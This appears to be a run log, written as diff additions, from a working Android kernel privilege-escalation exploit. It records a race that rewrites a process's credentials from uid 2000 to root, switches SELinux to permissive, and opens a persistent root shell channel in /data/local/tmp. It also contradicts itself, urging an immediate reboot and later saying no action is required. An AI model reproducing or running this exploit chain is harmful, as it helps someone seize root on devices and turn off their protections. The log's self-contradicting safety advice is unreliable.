+[*] consumer FIRE seq=1 tid=22240 self=22242 cpu=0 calls_this=0
+[*] consumer seq=1 setattr done tid=22240 nice=1 ret=0 errno=0 self=22242 cpu=0 stamp_ret=-1 stamp_errno=99
+[*] mcast route won seq=1 walk#4 lock=ffffff8013c84f30
+[*] mcast route done=1 calls=1 success=1 step=0 errno=0 restamps=3028
+[*] owner holding f_pi_target, chained on f_pi_chain ret=0 errno=0 cpu=2
+[*]   [ckpt] route_done step=0 err=0 calls=1 success=1
+[*] [T+35355ms]   PI route done
+[-]   self uid=2000 euid=2000 (post-route)
+[*] waited 17700ms for the cred pair (cred/real_cred now match)
+[+] payload creds normalised to uid=0 gid=0
+[+] real_cred store verified: child real_cred uid 2000 -> 0
+[+] real_cred store verified: child real_cred uid 2000 -> 0
+[-] second shot (fresh page) routed=1 (verified=1)
+[+] W2 witness: beacon lead_uid=0 -- child_task really is uid 0 (independent of the route)
+[*] purge: 1 artifact(s) from an earlier run removed
+[-] restore agent: payload artefacts appeared -- restoring SELinux
+gl: no live root channel in /data/local/tmp -- the payload listener is not running (reboot, SIGKILL, or a chain that never completed)
+gl: removed 2 stale artifact(s); re-run the exploit to get a working su
+[*] file channel: fds ready (req=4 out=5 state=6 live=7) in /data/local/tmp
+[*] file channel: listener forked pid=22266
+[GLROOT] payload: doors open
+[GLROOT] shell up
+uid=0(root) gid=0(root) groups=0(root) context=u:r:kernel:s0
+enforce=Permissive
+srw-rw-rw- 1 root root 0 2026-10-25 20:36 /data/local/tmp/glroot.sock
+[-] ORACLE child exit: exited=1 code=0 signalled=0 sig=0
+[-] SELinux restore through root FAILED (enforce=0 checkreqprot=1) -- REBOOT NOW (leaving it permissive kills system_server then zygote)
+[-] SELinux restore through root FAILED (enforce=0 checkreqprot=1) -- REBOOT NOW (leaving it permissive kills system_server then zygote)
+0
+[+] root channel USABLE via the file channel (/data/local/tmp/.glreq -> .glout); `su` will work in this and the enforcing state
+[+] no app seccomp filter (adb/shell flow); skipping W3
+[*] [T+59264ms] exploit complete
+[-] SELinux left permissive (enforce=0).  Per this kernel/build that is a supported state and the exploit's writes still land.  No action is required.
+[-] temporary root ready; root manager handoff pending
